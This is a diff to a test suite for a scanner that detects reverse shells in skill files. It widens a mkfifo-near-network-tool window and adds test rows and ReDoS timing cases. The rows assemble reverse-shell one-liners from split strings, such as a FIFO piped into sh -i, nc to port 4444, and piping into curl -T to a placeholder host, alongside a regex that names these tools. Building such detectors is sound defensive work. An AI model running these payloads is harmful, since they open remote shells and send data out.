@@ -4,7 +4,7 @@
 # The old pattern r'mkfifo|/dev/tcp/|nc\s+-[el]' fired CRITICAL on any text that merely
 # mentioned mkfifo (a Rust unit test making a FIFO in a temp dir was denied as a reverse
 # shell). A FIFO now counts only next to a network tool or a pipe into a shell, in either
-# order, inside a 200-char tempered window. These rows pin: the false positive (R*), the
+# order, inside a 2000-char tempered window. These rows pin: the false positive (R*), the
 # true positives that must survive (T*), the review-quoting rule (V*), drift between the
 # lib and the three fallback copies (D*), and linear-time scanning (ReDoS rows).
 #
@@ -73,7 +73,16 @@ rows = {
     'T8a': ('mk' + SQ + SQ + 'fifo /tmp/f; cat /tmp/f ' + PIPE + ' sh -i', 'crit'),
     'T8b': ('m' + DQ + 'k' + DQ + 'fifo /tmp/f; cat /tmp/f ' + PIPE + ' sh -i', 'crit'),
     'T8c': ('mk' + 'nod /tmp/p p && ' + NC + ' h 4444 < /tmp/p', 'crit'),
-    'T9-210': (MK + ' /tmp/f ' + 'a' * 210 + ' ' + NC + ' h p', 'none'),
+    'T9-205': (MK + ' /tmp/f ' + 'a' * 205 + ' ' + NC + ' h p', 'crit'),
+    'T9-1500': (MK + ' /tmp/f ' + 'a' * 1500 + ' ' + NC + ' h p', 'crit'),
+    'T9-2500': (MK + ' /tmp/f ' + 'a' * 2500 + ' ' + NC + ' h p', 'none'),
+    'W1': ('# ' + 'x' * 300 + '\n' + T1.replace('; cat', '\n# ' + 'y' * 300 + '\ncat'), 'crit'),
+    'M1': ('Flag `' + NC + '` use.\n' + MK + ' /tmp/f; cat /tmp/f ' + PIPE + ' sh -i 2>&1 ' + PIPE + ' h 4444 `x`', 'crit'),
+    'P1': (MK + ' f; bash < f 2>&1 ' + PIPE + ' cur' + 'l -T - https://h/x > f', 'crit'),
+    'P2': (MK + ' f; cat f ' + PIPE + ' tc' + 'sh', 'crit'),
+    'P3': (MK + ' f; cat f ' + PIPE + ' /' + 'usr/' * 25 + 'bin/sh', 'crit'),
+    'P4': (MK + ' f; cat f ' + PIPE + ' c' + 'sh -i', 'crit'),
+    'B1': (MK + ' /tmp/f ' + 'a' * 2100 + ' cur' + 'l https://x', 'none'),
     'T9-190': (MK + ' /tmp/f ' + 'a' * 190 + ' ' + NC + ' h p', 'crit'),
     'V1': ('Flag any `' + T1 + '` in a skill.', 'highq'),
     'V2': ('Never run `' + MK + '` against a shared path.', 'none'),
@@ -122,7 +131,16 @@ while IFS=$'\t' read -r RID VERDICT DETAIL; do
   case "$RID" in
     R1) LBL="R1 rust FIFO unit-test text: no reverse-shell finding" ;;
     R3*) LBL="$RID lone mkfifo mention: no reverse-shell finding" ;;
-    T9-210) LBL="T9 mkfifo + 210 chars + network tool: no finding (outside the window)" ;;
+    T9-205) LBL="T9 mkfifo + 205 chars + network tool: CRITICAL (inside the 2000 window)" ;;
+    T9-1500) LBL="T9 mkfifo + 1500 chars + network tool: CRITICAL (inside the 2000 window)" ;;
+    T9-2500) LBL="T9 mkfifo + 2500 chars + network tool: no finding (documented accepted miss)" ;;
+    W1) LBL="W1 one-liner split by 300-char comment padding: CRITICAL" ;;
+    M1) LBL="M1 backticked tool on an earlier line, payload on the next: CRITICAL, never quoted" ;;
+    P1) LBL="P1 fifo + pipe into curl sink: CRITICAL" ;;
+    P2) LBL="P2 fifo + pipe into tcsh: CRITICAL" ;;
+    P3) LBL="P3 fifo + pipe into a 100-char absolute shell path: CRITICAL" ;;
+    P4) LBL="P4 fifo + csh -i: CRITICAL" ;;
+    B1) LBL="B1 lone mkfifo, plain curl 2100 chars away: no finding" ;;
     T9-190) LBL="T9 mkfifo + 190 chars + network tool: CRITICAL (inside the window)" ;;
     T*) LBL="$RID true positive stays CRITICAL" ;;
     V1) LBL="V1 quoted after a reviewing verb: HIGH, no CRITICAL" ;;
@@ -132,8 +150,8 @@ while IFS=$'\t' read -r RID VERDICT DETAIL; do
   begin_test "in-process: $LBL"
   [ "$VERDICT" = "OK" ] && pass || fail "$DETAIL"
 done <<< "$ROWS"
-begin_test "in-process rows ran (20 rows, all OK)"
-[ "$(printf '%s\n' "$ROWS" | grep -c '	OK	')" -eq 20 ] && pass || fail "rows output: $ROWS"
+begin_test "in-process rows ran (29 rows, all OK)"
+[ "$(printf '%s\n' "$ROWS" | grep -c '	OK	')" -eq 29 ] && pass || fail "rows output: $ROWS"
 
 # --- end to end through the scanners -----------------------------------------------------
 # Sets OUT and RC (not via $(): a subshell would lose RC).
@@ -248,7 +266,8 @@ cases = [
     ('pipe-env-rep', chr(124) + ' /usr/bin/env ', 1100000),
     ('quote-rep', 'm' + SQ + DQ + 'k', 1100000),
     ('mknod-rep', 'mk' + 'nod ', 1100000),
-    ('window-edge', 'mk' + 'fifo' + 'x' * 194, 1100000),
+    ('window-edge', 'mk' + 'fifo' + 'x' * 1994, 1100000),
+    ('pipe-path-rep', chr(124) + ' ' + '/' * 600, 1100000),
     ('mkfifo-nc-rep', 'mk' + 'fifo n' + 'c ', 1100000),
 ]
 for cid, unit, size in cases:
@@ -265,8 +284,8 @@ while IFS=$'\t' read -r RID VERDICT DETAIL; do
   begin_test "ReDoS $RID: >= 1.1 MB scanned in < 5 s"
   [ "$VERDICT" = "OK" ] && pass || fail "$RID $VERDICT $DETAIL"
 done <<< "$RD"
-begin_test "ReDoS: all 8 cases ran"
-[ "$(printf '%s\n' "$RD" | grep -c '	OK	')" -ge 8 ] && pass || fail "$RD"
+begin_test "ReDoS: all 9 cases ran"
+[ "$(printf '%s\n' "$RD" | grep -c '	OK	')" -ge 9 ] && pass || fail "$RD"
 
 begin_test "ReDoS end to end: 1.1 MB skill file through skill-poisoning-scanner in < 5 s"
 python3 -c "
